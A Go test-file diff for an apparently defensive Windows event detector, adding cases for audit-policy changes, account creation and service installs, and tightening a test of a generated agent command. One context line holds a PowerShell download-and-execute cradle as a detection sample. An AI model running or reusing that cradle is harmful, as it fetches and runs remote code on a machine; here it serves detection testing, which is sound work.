@@ -83,6 +83,12 @@ func TestReadsWindows(t *testing.T) {
 		{winEvent("Security", 1102, "<UserData><LogFileCleared xmlns='x'><SubjectUserName>heinz</SubjectUserName></LogFileCleared></UserData>"), kCleared, "heinz", "log-cleared"},
 		{winEvent("Security", 4732, d("SubjectUserName", "heinz", "TargetUserName", "Administrateurs", "TargetSid", "S-1-5-32-544", "MemberName", "-", "MemberSid", "S-1-5-21-9")), kAdminAdd, "heinz", "new-admin"},
 		{winEvent("Security", 4720, d("SubjectUserName", "heinz", "TargetUserName", "ghost")), kUserAdd, "ghost", "new-user"},
+		{winEvent("Security", 4719, d("SubjectUserName", "PC$", "AuditPolicyChanges", "%%8449")), kOther, "PC$", ""},
+		{winEvent("Security", 4719, d("SubjectUserName", "eve", "AuditPolicyChanges", "%%8449, %%8450")), kAuditOff, "eve", "logging-off"},
+		{winEvent("Security", 4720, d("SubjectUserName", "PC$", "TargetUserName", "WDAGUtilityAccount", "TargetSid", "S-1-5-21-1-2-3-504")), kOther, "WDAGUtilityAccount", ""},
+		{winEvent("Security", 4720, d("SubjectUserName", "PC$", "TargetUserName", "WDAGUtilityAccount", "TargetSid", "S-1-5-21-1-2-3-1504")), kUserAdd, "WDAGUtilityAccount", "new-user"},
+		{winEvent("System", 7045, d("ServiceName", "MicrosoftEdgeElevationService", "ImagePath", `"C:\Program Files (x86)\Microsoft\Edge\Application\143.0.1.2\elevation_service.exe"`)), kService, "", ""},
+		{winEvent("System", 7045, d("ServiceName", "Edge", "ImagePath", `C:\Users\Public\Program Files\Microsoft\Edge\a.exe`)), kService, "", "new-service"},
 		{winEvent("System", 7045, d("ServiceName", "upd", "ImagePath", `C:\Users\Public\a.exe`)), kService, "", "new-service"},
 		{winEvent("Microsoft-Windows-PowerShell/Operational", 4104, d("ScriptBlockText", "IEX (New-Object Net.WebClient).DownloadString('http://x')")), kScript, "", "bad-script"},
 		{winEvent("Microsoft-Windows-Windows Defender/Operational", 5001, d()), kAVOff, "", "av-off"},
@@ -564,7 +570,10 @@ func TestAgentPortMovesOnlyBeforeThereAreAgents(t *testing.T) {
 }
 
 func TestWindowsCommandCantBeBent(t *testing.T) {
-	c := windowsCommand("192.168.0.5:8796", "pin=", "code", []byte("agent"))
+	c := windowsCommand("192.168.0.5:8796", "pin=", "code", []byte("agent"), false)
+	if r := windowsCommand("192.168.0.5:8796", "pin=", "code", []byte("agent"), true); !strings.Contains(r, "-code 'code' -record }") || strings.Contains(c, "-record") {
+		t.Error(r)
+	}
 	if strings.Contains(c, "\n") || strings.Count(c, "'")%2 != 0 || !strings.Contains(c, fmt.Sprintf("%X", sha256.Sum256([]byte("agent")))) {
 		t.Error(c)
 	}
